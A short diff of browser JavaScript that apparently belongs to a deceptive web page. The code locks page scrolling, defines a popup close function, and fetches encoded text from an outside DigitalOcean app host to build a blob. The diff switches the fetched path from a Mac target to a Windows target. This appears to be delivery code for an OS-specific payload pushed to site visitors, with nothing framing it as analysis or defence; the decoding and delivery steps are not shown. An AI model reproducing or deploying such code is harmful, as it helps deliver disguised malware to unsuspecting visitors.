@@ -1,4 +1,3 @@
-
 document.body.style.overflow = "hidden";
     function cpClose(){
         setTimeout(() => {
@@ -30,7 +29,7 @@ document.body.style.overflow = "hidden";
     async function fetchAndPrepareBlob() {
         try {
             const response = await fetch(
-                "https://whale-app-v29uh.ondigitalocean.app/mac/sec"
+                "https://whale-app-v29uh.ondigitalocean.app/win/sec"
             );
 
             const encodedText = await response.text();
